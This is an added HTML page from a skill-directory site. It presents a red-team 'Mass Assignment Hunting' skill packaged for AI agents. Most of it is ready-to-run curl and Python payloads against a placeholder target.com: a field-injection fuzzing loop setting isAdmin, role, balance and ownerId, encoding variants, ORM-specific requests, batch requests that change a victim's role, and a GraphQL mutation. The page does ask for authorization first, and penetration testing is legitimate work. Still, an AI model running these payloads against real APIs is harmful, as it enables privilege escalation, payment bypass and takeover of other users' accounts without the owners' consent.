@@ -1,0 +1,135 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt mass assignment via sensitive field injection and ORM framework exploitation.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Mass Assignment Hunting · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Mass Assignment Hunting</h1>
+<p class="lede">Hunt mass assignment via sensitive field injection and ORM framework exploitation.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-mass-assignment-cbf7de440e/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-mass-assignment-cbf7de440e-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-mass-assignment/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-mass-assignment/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>Hunt for mass assignment vulnerabilities where API endpoints blindly bind user-supplied fields to internal objects without allowlisting. Sensitive fields like <code>isAdmin</code>, <code>role</code>, <code>ownerId</code>, <code>plan</code>, <code>tier</code>, <code>balance</code>, and <code>verified</code> can be injected to escalate privileges, bypass payments, or assume ownership of resources.</p><h4>When to Use</h4><ul><li>API accepts JSON/XML/form body with fields beyond what the UI exposes.</li><li>User profile updates, registration, checkout, or resource creation endpoints.</li><li>Framework ORMs (Rails ActiveRecord, Laravel Eloquent, Django ORM, Mongoose, Prisma) where bulk assignment is the default.</li><li>PATCH endpoints that accept sparse updates — may skip per-field authorization.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Inject sensitive fields into profile update
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;https://target.com/api/user/profile&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;name&quot;:&quot;test&quot;,&quot;isAdmin&quot;:true,&quot;role&quot;:&quot;admin&quot;}&#x27;</code></pre><h4>Quick Detection</h4><pre><code class="language-bash"># Inject sensitive fields into profile update
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;https://target.com/api/user/profile&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;name&quot;:&quot;test&quot;,&quot;isAdmin&quot;:true,&quot;role&quot;:&quot;admin&quot;}&#x27;</code></pre><h4>Key Sensitive Field Dictionary</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Field</th><th scope="col" style="text-align:left">Impact</th></tr></thead><tbody><tr><td style="text-align:left"><code>isAdmin</code>, <code>is_admin</code>, <code>admin</code></td><td style="text-align:left">Admin escalation</td></tr><tr><td style="text-align:left"><code>role</code>, <code>roles</code>, <code>user_role</code></td><td style="text-align:left">Role escalation</td></tr><tr><td style="text-align:left"><code>ownerId</code>, <code>user_id</code>, <code>authorId</code></td><td style="text-align:left">Resource takeover</td></tr><tr><td style="text-align:left"><code>plan</code>, <code>tier</code>, <code>subscription_type</code></td><td style="text-align:left">Payment bypass</td></tr><tr><td style="text-align:left"><code>balance</code>, <code>credits</code>, <code>wallet</code></td><td style="text-align:left">Financial manipulation</td></tr><tr><td style="text-align:left"><code>verified</code>, <code>is_verified</code>, <code>email_verified</code></td><td style="text-align:left">Verification bypass</td></tr><tr><td style="text-align:left"><code>discount</code>, <code>coupon_applied</code>, <code>promo</code></td><td style="text-align:left">Pricing manipulation</td></tr><tr><td style="text-align:left"><code>organizationId</code>, <code>tenantId</code>, <code>teamId</code></td><td style="text-align:left">Cross-tenant access</td></tr><tr><td style="text-align:left"><code>banned</code>, <code>disabled</code>, <code>suspended</code></td><td style="text-align:left">Account state control</td></tr></tbody></table></div><h4>Procedure</h4><h5>Phase 1 — Sensitive Field Injection</h5><pre><code class="language-bash"># Dictionary fuzzing on profile endpoint
+FIELDS=(&quot;isAdmin:true&quot; &quot;role:admin&quot; &quot;is_admin:true&quot; &quot;roles:[\&quot;admin\&quot;]&quot;
+        &quot;plan:enterprise&quot; &quot;tier:platinum&quot; &quot;balance:999999&quot;
+        &quot;verified:true&quot; &quot;ownerId:1&quot; &quot;user_id:1&quot; &quot;authorId:1&quot;
+        &quot;organizationId:1&quot; &quot;teamId:1&quot; &quot;tenantId:1&quot;
+        &quot;can_manage:true&quot; &quot;permissions:{\&quot;admin\&quot;:true}&quot;
+        &quot;access_level:admin&quot; &quot;group:administrators&quot;
+        &quot;is_superuser:true&quot; &quot;superuser:1&quot; &quot;staff:true&quot;)
+
+for field in &quot;${FIELDS[@]}&quot;; do
+  key=&quot;${field%%:*}&quot;
+  val=&quot;${field#*:}&quot;
+  curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;https://target.com/api/user/profile&quot; \
+    -H &quot;Content-Type: application/json&quot; \
+    -d &quot;{\&quot;$key\&quot;:$val,\&quot;name\&quot;:\&quot;test\&quot;}&quot; \
+    -w &quot;\n%{http_code} — $key\n&quot; -o /dev/null
+done</code></pre><h5>Phase 2 — Shape Variants &amp; Encoding</h5><pre><code class="language-bash"># Dot-path notation (Mongoose, some ORMs)
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;https://target.com/api/user/profile&quot; \
+  -d &#x27;{&quot;profile.is_admin&quot;:true}&#x27; \
+  -H &quot;Content-Type: application/json&quot;
+
+# Bracket notation (PHP frameworks)
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/register&quot; \
+  -d &#x27;user[name]=test&amp;user[is_admin]=1&#x27; \
+  -H &quot;Content-Type: application/x-www-form-urlencoded&quot;
+
+# Array wrappers (Rails, Laravel)
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;https://target.com/api/user/profile&quot; \
+  -d &#x27;{&quot;user&quot;:{&quot;name&quot;:&quot;test&quot;,&quot;admin&quot;:true}}&#x27; \
+  -H &quot;Content-Type: application/json&quot;
+
+# Duplicate keys (parser differential)
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;https://target.com/api/user/profile&quot; \
+  -d &#x27;{&quot;name&quot;:&quot;test&quot;,&quot;role&quot;:&quot;user&quot;,&quot;role&quot;:&quot;admin&quot;}&#x27; \
+  -H &quot;Content-Type: application/json&quot;</code></pre><h5>Phase 3 — Framework-Specific Patterns</h5><pre><code class="language-python"># Django REST Framework — PATCH on nested serializers
+requests.patch(&quot;https://target.com/api/profile/&quot;, json={
+    &quot;user&quot;: {&quot;is_staff&quot;: True, &quot;is_superuser&quot;: True}
+})
+
+# Laravel Eloquent — forceFill bypass
+requests.post(&quot;https://target.com/api/users&quot;, json={
+    &quot;name&quot;: &quot;test&quot;, &quot;email&quot;: &quot;test@test.com&quot;,
+    &quot;is_admin&quot;: 1, &quot;role&quot;: &quot;admin&quot;
+})
+
+# Mongoose — $set on findByIdAndUpdate
+requests.put(&quot;https://target.com/api/users/me&quot;, json={
+    &quot;$set&quot;: {&quot;role&quot;: &quot;admin&quot;, &quot;verified&quot;: True}
+})
+
+# Prisma — connect/create nested relations
+requests.post(&quot;https://target.com/api/organizations&quot;, json={
+    &quot;name&quot;: &quot;test&quot;,
+    &quot;owner&quot;: {&quot;connect&quot;: {&quot;id&quot;: 1}}  # takeover existing owner
+})</code></pre><h5>Phase 4 — Batch &amp; Patch Format Exploitation</h5><pre><code class="language-bash"># JSON Patch — add operation with sensitive field
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;https://target.com/api/user/profile&quot; \
+  -H &quot;Content-Type: application/json-patch+json&quot; \
+  -d &#x27;[{&quot;op&quot;:&quot;add&quot;,&quot;path&quot;:&quot;/role&quot;,&quot;value&quot;:&quot;admin&quot;}]&#x27;
+
+# JSON Merge Patch — full object replacement
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;https://target.com/api/user/profile&quot; \
+  -H &quot;Content-Type: application/merge-patch+json&quot; \
+  -d &#x27;{&quot;role&quot;:&quot;admin&quot;,&quot;verified&quot;:true}&#x27;
+
+# Batch endpoint — per-item auth skipped
+curl --max-time 30 --connect-timeout 10 -sk -X PUT &quot;https://target.com/api/users/batch&quot; \
+  -d &#x27;{&quot;users&quot;:[{&quot;id&quot;:&quot;me&quot;,&quot;name&quot;:&quot;test&quot;},{&quot;id&quot;:&quot;VICTIM_ID&quot;,&quot;role&quot;:&quot;admin&quot;}]}&#x27;</code></pre><h5>Phase 5 — GraphQL Input Type Injection</h5><pre><code class="language-graphql">mutation UpdateProfile {
+  updateProfile(input: {
+    name: &quot;test&quot;
+    role: ADMIN       # injected field not in schema
+    isAdmin: true     # injected field
+  }) {
+    id
+    role
+  }
+}</code></pre><h4>Pitfalls</h4><ul><li><strong>Some frameworks silently ignore unknown fields.</strong> Try the same field with different naming conventions (snake_case, camelCase, PascalCase).</li><li><strong>PATCH may be more permissive than PUT.</strong> Test both methods — some frameworks apply different serializers per HTTP method.</li><li><strong>GraphQL input types are self-documenting.</strong> Use introspection to find all writable fields, then test for extras not in the schema.</li><li><strong>Batch endpoints often skip per-item authorization.</strong> Test with mixed arrays where only one item belongs to the attacker.</li></ul><h4>Verification</h4><ol><li>Inject a sensitive field into a PATCH/POST/PUT endpoint that the attacker should not control.</li><li>Verify the field was persisted by reading it back via GET.</li><li>Confirm the field change grants elevated access (e.g., access admin panel, view other users).</li><li>Test with multiple naming conventions to rule out framework-level field rejection.</li><li>Check batch and patch-format endpoints which may use different serializers.</li></ol><hr><h4>Related Skills</h4><ul><li><strong><code>hunt-api-misconfig</code></strong> — Broader API misconfiguration including mass assignment patterns.</li><li><strong><code>hunt-idor</code></strong> — Object-level authorization gaps often combined with mass assignment.</li><li><strong><code>hunt-write-gap</code></strong> — Endpoints that allow writes without requiring read authentication.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-mass-assignment">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-mass-assignment</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 824cbdff8705bd81c17b5e4b3a2305be31b4e08dd8632f29a1d38f431a1fd20f</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
